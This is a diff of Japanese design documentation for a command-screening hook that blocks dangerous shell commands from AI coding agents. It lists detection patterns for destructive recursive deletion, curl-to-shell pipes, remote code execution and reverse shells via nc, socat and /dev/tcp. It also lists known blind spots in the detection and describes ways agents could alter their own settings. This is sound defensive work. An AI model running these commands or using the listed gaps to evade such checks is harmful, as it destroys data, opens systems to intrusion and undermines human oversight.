@@ -19,7 +19,8 @@ ptuf は built-in pack を持つ。pack は config の `packs.<name>.enabled` �
 
 | Rule id | Decision | hardDeny | severity |
 | --- | --- | --- | --- |
-| `core.filesystem.destructive-rm` | deny | true | critical |
+| `core.filesystem.destructive-rm` | deny / ask | true | critical |
+| `core.filesystem.rm-unknown-directory` | ask | false | high |
 
 現在は `rm -rf /`, `rm -rf ~`, repo root や親 directory への危険な再帰削除を
 主対象にする。`-f` は条件にしない (`rm -r ~` も deny): `rm` が自分から確認するのは
@@ -29,8 +30,18 @@ ptuf は built-in pack を持つ。pack は config の `packs.<name>.enabled` �
 スラッシュを畳み込み (`//etc` → `/etc`)、末尾 `/` を除去する。`..` を含む
 ターゲットは shell 展開前に解決先が読めないため悲観的に destructive 扱いとする。
 絶対パスで第1パスセグメントに glob メタ (`*`, `?`, `[`) を含むターゲットも
-同様に悲観 deny する (`/e*` → `/etc` 展開しうる)。第2セグメント以降の glob
-(`/tmp/*` 等) は既存の system-root 前置判定に委ね allow を維持する。
+同様に悲観 deny する (`/e*` → `/etc` 展開しうる)。macOS で `/etc` などの実体がある
+`/private` の直下も第1セグメントと同じに扱う。第2セグメント以降の glob
+(`/tmp/*` 等) は既存の system-root 前置判定に委ね allow を維持する。例外は、
+ホームや共有ルートの直下をすべて選ぶ glob (`*`、`.*`、`[!.]*`、`*/*` のように、
+名前を絞る文字がないもの):
+
+- `/home/alice/*`、`/Users/alice/*` は `~/*` と同じく deny
+- `/mnt/*`、`/srv/*`、`/Volumes/*`、`/private/var/*` など、ルート自体だけを保護する場所は
+  ask。中身の削除は日常的な操作でもあるが、`hardDeny` の deny は allowlist でも
+  外せないため、その場で許可できる ask に留める
+
+`/home/alice/foo*`、`/home/alice/*/node_modules`、`/mnt/scratch/build` は allow のまま。
 `sudo rm -rf /` や
 `doas -u root rm -rf /etc`、`env rm -rf /`、`command rm -rf /` のような
 プレフィックスラッパー (権限昇格系 `sudo` / `doas` / `pkexec` / `run0`、および
@@ -56,11 +67,39 @@ inline `KEY=VALUE` 代入も跨ぐ)、`su -c '...'` の内側コードは再 par
   allow にする。hardDeny なので、絞っている削除を誤って止めると回避手段がないため。
   知らない条件の否定は除外だけの条件として扱い、deny にする。
 
+### 作業ディレクトリの追跡
+
+相対パスの対象は、同じ行の中で移った先と結合してから判定する (`cd /usr && rm -rf lib`)。
+追跡は `src/facts/workdir.rs` にあり、self-protection と共有する。
+
+- 読むのは `cd` / `pushd` / `popd` と、`env -C` / `sudo -D` / `unshare --wd` /
+  `systemd-run --working-directory` など wrapper のオプション。`( … )`、パイプ、`&`、
+  `bash -c` の中での移動は外に影響しない。
+- 移動先は 1 つに決まらないことがある。`cd a || cd b`、`if`、存在しない
+  ディレクトリへの `cd` (失敗しうる) では、ありうる場所をすべて調べ、1 つでも危険なら
+  止める。存在するディレクトリへの `cd` の失敗は、`||` と `else` の側でだけ考える。
+  同時に追うのは 8 か所、深さは 64 まで、`pushd` は 8 段までで、超えたら「読めない」とする。
+- 移動先がリポジトリ (なければ hook の作業ディレクトリ) か `additionalWorkspaces` の中なら、
+  移動していないときと同じに扱う。`/root/app` や `/opt/app` にあるプロジェクトで
+  `cd /opt/app && rm -rf build` を止めないため。リポジトリが `/` や `$HOME`、
+  system root そのものの場合は、この扱いをしない。
+- 移動先が実行時まで決まらない場合 (`cd "$DIR" && rm -rf lib`、対応する `pushd` のない
+  `cd -`) は、`core.filesystem.rm-unknown-directory` が Ask を返す。`destructive-rm` は
+  hardDeny で allowlist を使えないので、rule を分けてある。
+  `cd "$(git rev-parse --show-toplevel)"` と `cd "$(mktemp -d)"` は読める形として扱う。
+
+既知の取り逃し: 行をまたいだ移動 (前の呼び出しで `cd` した先での `rm -rf lib`)、
+`source` したファイルの中での移動、ループの 2 周目で効く移動、
+symlink の先が保護対象のディレクトリ (`cd link && rm -rf lib`)、ログインシェルの開始位置
+(`su - root -c 'rm -rf *'`)、同じ行で先に消したディレクトリへの `cd` の失敗。
+
 ## `core.network`
 
 | Rule id | Decision | hardDeny | severity |
 | --- | --- | --- | --- |
 | `core.network.remote-script-pipe` | deny | true | critical |
+| `core.network.remote-code-exec` | deny | true | critical |
+| `core.network.reverse-shell` | deny | true | critical |
 | `core.network.download-then-exec` | ask | false | high |
 
 `core.network.download-then-exec` は同じ Bash 呼び出しの中で fetcher
@@ -72,7 +111,21 @@ head (`./i.sh`, `/tmp/i.sh`) または interpreter / `source` / `.` の第 1
 実行する形も拾う (`wget -P /tmp URL && cd /tmp && bash i.sh`)。
 保存先の読み方は `core.self_protection` と同じ (「ダウンローダの保存先」の段落)。
 
-現在の対象は remote script pipe に限定される。例:
+同じ rule は、取得と実行が 1 つになった次の形にも Ask を返す。
+
+- URL を直接実行する: `deno run` / `bun run` / `npx` / `pnpm dlx` / `uv run` / `uvx --from` / `pipx run` の
+  プログラム名、`pip` / `npm` / `cargo` / `dnf` / `rpm` などの install 対象が URL のとき。名前だけの
+  `npx eslint` や `pip install requests` は対象外。実行するプログラムより後ろの引数
+  (`npx playwright open https://…`) と、`--registry URL` のような接続先の指定も数えない
+- コードの中で URL を読む: `pwsh -c "iwr URL | iex"`、`Rscript -e 'source("http…")'`、
+  `php -r 'include "http…"'` など
+- `git clone` / `gh repo clone` したディレクトリのファイルを実行する。`make` や `npm install` のように
+  clone を読むビルドは対象外 (普段の作業と区別できないため)
+- `scp` / `rsync` / `aws s3 cp` などで取得したファイルを実行する
+- 取得した内容を別のマシンやコンテナのシェルに渡す: `curl … | ssh h bash`、`| docker exec -i c sh`。
+  動くのが手元ではないので Deny にはしない
+
+`core.network.remote-script-pipe` は、取得側と実行側の名前の一覧だけで判定する。例:
 
 - `curl ... | bash`
 - `wget -qO- ... | sh`
@@ -87,6 +140,24 @@ skip する)。fetcher / interpreter の
 head は `head_basename` で basename 化するため `/usr/bin/curl ... | /bin/bash` の
 ようなフルパス head も拾う。subst 再帰は fresh `seen_from` なので
 `echo <(curl) | bash` は発火しない。
+
+`core.network.remote-code-exec` は、名前だけでは決まらない形を扱う。plugin DSL では書けないので
+`src/rules/remote_code.rs` にある。実行側がプログラムを**どこから読むか** (標準入力、script の引数、
+`-c` の値) を調べ、そこに取得した内容が届くときだけ発火する。そのため
+`gh api … | python3 -c '…'` や `… | python3 -m json.tool` のようにデータとして読む形は対象外。
+
+- 取得側: 上の一覧に加えて `gh api`、`glab api`、`ssh`、`aws s3 cp`、`gsutil cat`、`kubectl get`、`rsync` など
+- 実行側: 上の一覧に加えて `rbash`、`nodejs`、`irb`、`guile` など、引数で決まる `awk -f -` /
+  `make -f -` / `tcc -run -`、コマンドのない `sudo -s` / `su -`
+- 渡し方: pipe、`<( )`、`$( )`、変数 (`V=$(curl …); python3 <<< "$V"`)、`exec 3< <(curl …); bash <&3`、`mkfifo`
+
+`remote-script-pipe` が発火するコマンドでは黙る (報告を 1 つにするため)。
+
+`core.network.reverse-shell` は、シェルの入出力がネットワークにつながる形を Deny する:
+`nc` / `ncat` の `-e` / `-c` / `--sh-exec` の値がシェル、`socat` の `EXEC:` / `SYSTEM:` がシェルで相手が
+TCP などのとき、標準入力を実行するシェルの redirect 先が `/dev/tcp/…`、
+`cat f | sh -i | nc h 80 > f`。`-e` / `-c` は版によって別の意味 (TLS、改行) なので、値がシェルの
+ときだけ数える。`bash x.sh > /dev/tcp/h/80` は出力を送るだけなので対象外。
 
 ## `core.secrets`
 
@@ -498,6 +569,7 @@ Bash からの書き込み先として、次のものを保護対象と照合す
 - git が上書き・削除する pathspec (`git checkout` / `git restore` / `git rm`、下記)。`git mv` は `mv` と同じに読む
 - 出力オプションの値: `sort -o` / `--output`、`rsync --log-file` / `--write-batch` / `--only-write-batch` (`FILE.sh` も)
 - `tar` / `unzip` の展開先と、`tar` が作成・更新する archive (下記)
+- `find` が消すファイルと、`find` から別のコマンドに渡るファイル (下記)
 
 `rm` / `mv` については、保護対象の祖先ディレクトリも一致とみなす (`rm -rf .claude`、`mv ~/.config/ptuf x`)。ただし `/` と `$HOME` 自体は `core.filesystem.destructive-rm` の担当なので除く。
 
@@ -541,6 +613,25 @@ archive の展開先は次のように読む。
 - 書き込まれる名前は archive の中にあって読めないので、上の「名前が読めない場合」と同じに扱う。archive は下位ディレクトリも書くため、`DIR` より深い位置に実在する保護対象も一致とみなす (`tar -xf x.tar -C .github`)。ただし repo root や `$HOME` を含むディレクトリは除く。
 - `tar` のモードが読めない場合 (`tar $OPTS -C DIR`) は展開とみなす。一覧・比較 (`tar -t` / `-d`、`unzip -l`) と標準出力への展開 (`tar -O`、`unzip -p`) は対象外。
 
+`find` は、開始パスの下にある保護対象ごとに条件式を左から評価し、次のどれかが保護対象に届きうるなら一致とみなす。
+
+- `-delete`
+- `-exec` / `-execdir` / `-ok` / `-okdir` のコマンド。`{}` をそのファイルに置き換え、ほかの書き込みと同じに読む。途中のディレクトリに届く場合も見る (`find . -name .claude -exec rm -rf {} +`)。`-execdir` の相対パスはファイルのあるディレクトリから解決し、隣のファイルから届く書き込み (`-execdir rm settings.json`) は条件によらず対象とする。渡した先がさらに削除する `find` なら、その条件は読まず配下すべてを対象とする。
+- 表示した結果を読む `xargs` / `parallel` のコマンド。間に挟まる `sort` / `uniq` / `head` / `tail` / `cat` / `tee` は素通しとみなす。`grep` など、それ以外を挟むと追わない。`-printf '%h'` は親ディレクトリも渡るものとして扱う。
+- `-fprint FILE` / `-fprint0` / `-fprintf` / `-fls` の `FILE` は、条件によらず書き込み先とする。
+
+条件は次のように評価する。
+
+- `-name` / `-path` / `-regex` (と大文字小文字を区別しない形)、`-type`、`-size`、`-empty`、`-maxdepth` / `-mindepth`、`-prune`、`!`、`-o`、`,`、`( … )` を読む。保護対象を外す条件があれば allow になるので、広い削除は `-not -path './.claude/*'` などを付ければ通る。
+- `-mtime` など判断できない条件は「成り立つかもしれない」とし、否定しても同じに扱う。`-name "$X"` や `[[:alpha:]]` を含むパターン、(開始パスの数) × (式の要素数) が 1024 を超える呼び出しも同じ。
+- 開始パスが repo root・`$HOME`・それらを含むディレクトリなら、実在する保護対象だけを見る。存在しないファイルには `find` も届かないため。
+- サブディレクトリにある agent の設定は、開始パスがそれか収めるディレクトリを指すか (`find sub/.claude -delete`)、開始パスの直下に実在するときだけ見る。さらに深いものは探さない。
+- 開始パスが読めない場合 (`find $X …`) は、開始パスの末尾と `-name` / `-path` のリテラル部分を合わせて 2 成分以上が保護対象と一致するときだけ一致とみなす。`cd $X` の後の相対パスは、ほかの書き込みと同じくファイル名だけで照合する。
+- 中身を変えない `chmod` / `chown` / `chgrp` / `touch` と、ファイルを source とする `cp` / `ln` は、開始パスか `-name` などがファイルをリテラルで指すときだけ対象とする (`find . -type f -exec chmod 644 {} +` や `find . -type f -exec cp {} /tmp/b \;` は日常の操作)。`sed` は `-i` があるときだけ対象とする。
+- `-L` / `-follow` があると別名のパスで届きうるので、`-path` は最後の成分が合えば「成り立つかもしれない」とする。
+
+`ls FILE… | xargs COMMAND` も、`FILE` を `COMMAND` の引数として読む。`-d` のないディレクトリは中の名前が表示されるだけなので読まない。
+
 `xargs -I X` / `-i[X]` / `--replace[=X]` が実行するコマンド (`sh -c` の中身を含む) では、`X` を含む部分を「読めない」とみなす。`X` を含む source 名は「名前が読めない場合」になり (`xargs -I% cp /tmp/% .claude`)、書き込み先の途中や末尾の `X` は glob の `*` と同じに照合する (`xargs -I% cp x .claude/%`)。ただし先頭の `.` にも一致させ、末尾の `X` は repo root と `$HOME` 直下のファイルとは照合しない (`xargs -I% cp x/% ./%`)。`X` で始まる書き込み先は場所が分からないので、`X` より後ろのリテラル部分が 2 成分以上あるときだけ、それを保護対象の末尾と照合する。
 
 保護するのは、選ばれたプロジェクトだけではない。エージェントは `cd` や `git init` で「最も近いリポジトリ」を変えられるため、hook の作業ディレクトリと `CLAUDE_PROJECT_DIR` のそれぞれから上へたどり、次の階層の設定と hook をすべて守る。
@@ -551,7 +642,7 @@ archive の展開先は次のように読む。
 
 相対パスは hook の作業ディレクトリを起点にする。Claude Code は `cd` の結果を次の Bash に引き継ぎ、hook もその場所で動かす。実行ツールに作業ディレクトリの引数 (`workdir` / `cwd` / `working_directory` / `working_dir`) があれば、その場所からも解決し、どちらかが一致すれば deny する。エージェントが知らない引数は無視されうるので、それだけを信じると `cwd` を足すだけで判定をずらせる。OpenCode の `workdir` は実在する引数なので、起点をそれに置き換える。MCP の相対パスは、サーバがセッション開始時の場所に留まるため、プロジェクトのルートからも解決する。
 
-相対パスは、同じ Bash 呼び出し内のリテラルな `cd` / `pushd` を順に追って解決する (`cd .claude && echo {} > settings.json`)。`cd` 先の `..` は shell と同じく文字列として畳み、`cd -P` では symlink を辿る。`cd $X` や `cd -` のように移動先が分からない場合は、以後の相対パスの書き込みをファイル名だけで照合する。
+相対パスは、同じ Bash 呼び出し内で移った先と結合して解決する (`cd .claude && echo {} > settings.json`)。追跡の規則は [作業ディレクトリの追跡](#作業ディレクトリの追跡) と同じ。`cd` 先の `..` は shell と同じく文字列として畳み、`cd -P` では symlink を辿る。`cd $X` のように移動先が分からない場合は、以後の相対パスの書き込みをファイル名だけで照合する。
 writer head には in-place 編集系の `sponge` / `patch` / `ed` / `ex` と、`awk -i inplace` / `perl -i` / `ruby -i` も含める。
 
 保護対象と候補パスは、どちらも次の 3 つの形にしてから比較し、どれかが一致すれば deny する。対象のファイルがまだ存在しなくても比較できる。
@@ -601,6 +692,35 @@ bounded depth の再 parse により inner command と redirect が既存 rule
 opaque なので、`core.engine.dynamic-eval` が `Ask` を返してユーザに inner code
 確認を求める。`sudo bash -c …` のような権限昇格ラッパー経由も unwrap して
 評価する。
+ほかのツールが引数・stdin・スクリプトから起動するコマンドも同じく再 parse する。
+
+- 起動するだけの前置き (`fakeroot` / `setarch` / `arch` / `caffeinate` / `unbuffer` /
+  `xvfb-run` / `dbus-run-session` / `ltrace` / `proxychains` / `firejail` / `bwrap` / `screen`)
+  は `sudo` と同様に剥がす
+- 固有の機能を持つツール (`uv run` / `poetry run` / `pipenv run` / `pdm run` / `rye run` /
+  `conda run` / `bundle exec` / `pnpm exec` / `direnv exec` / `mise exec` / `dotenv` /
+  `nix … -c` / `gdb --args`) も剥がす。plugin の `headAny` は元の名前 (`uv`) にも一致する
+- `fd -x` は `find -exec` と同じく、外側の command を残して中身を足す
+- シェルコードを取るもの: `npx -c`、`nix-shell --run`、`hyperfine`、`tar --checkpoint-action=exec=` /
+  `--to-command` / `-I`、`awk` の `system()` とパイプ、`sed` の `e`、`vim -c '!…'`、
+  stdin の `at` / `crontab -` / `make -f -`
+- シェルの構文: `bash <(…)` / `source <(…)`、同じ行でリテラルに書いたファイルの実行
+  (`echo … > x.sh; bash x.sh`)、`alias`
+
+中身がコマンド行から読めない `bash <(./gen)`、`./gen | crontab -`、`awk '{system($0)}'`、
+`sed 's/…/…/e'` は本 rule が `Ask` を返す。
+
+表は網羅できないので受け皿を置く。表にないコマンドの引数に、保護対象の再帰削除
+(`destructive-rm` が deny する `rm` / `find`) が語の並びとして、または `sh -c` の中に現れたら
+本 rule が `Ask` を返す (`some-wrapper rm -rf /usr`、`docker exec c sh -c '…'`)。引数が文字列や
+固有の subcommand になる `echo` / `grep` / `git` などは除く。1 つの引用符に入った文字列は、
+メッセージや検索語と区別できないので対象外。`ssh HOST '…'` は消えるのが相手側のファイルなので
+`Deny` にはせず、同じ条件で `Ask` にする。それ以外の rule は相手側のパスを手元のものと
+取り違えるため、`ssh` の中身には適用しない。
+実行前に作られた中身の見えないファイル (`./gen > x.sh; bash x.sh`) は、通常のスクリプトの
+実行と同じく読まない。`{ …; } > x.sh` のように group の出力を書いたファイルも追わない。
+同じファイルに何度も書いた場合は、後の書き込みが実行されないこともある
+(`false && echo … > x.sh`) ので、書いた内容をすべて判定する。
 内容の見えない stdin をコマンドとして実行する `… | parallel` (command なし) も
 `… | sh` と同じく `Ask` にする。
 `tmux` の未知のオプション、実行時に決まるサブコマンド名 (`tmux $X`)、`send-keys -H`、
@@ -742,6 +862,10 @@ symlink を解決してから component 単位で `starts_with` 判定するた�
 `/work-evil` のような lookalike prefix では誤マッチしない。存在しない
 descendant については祖先まで遡って canonicalize し、`..` を自前で
 解決した正規化形を判定対象とする。
+
+存在しない相対パスを cwd の下とみなすのは、文字どおりに読めるものだけである。
+`$X`、`$(…)`、`~user/x`、`file:///…` のように実際の場所が分からない書き方や、
+Bash の `*/x` のように symlink へ展開されうる glob は、境界の外として扱う。
 
 `Glob` / `LS` は、一覧するディレクトリが境界の外なら止める ([cli-and-hooks.md](cli-and-hooks.md#検索と一覧の-tool))。
 
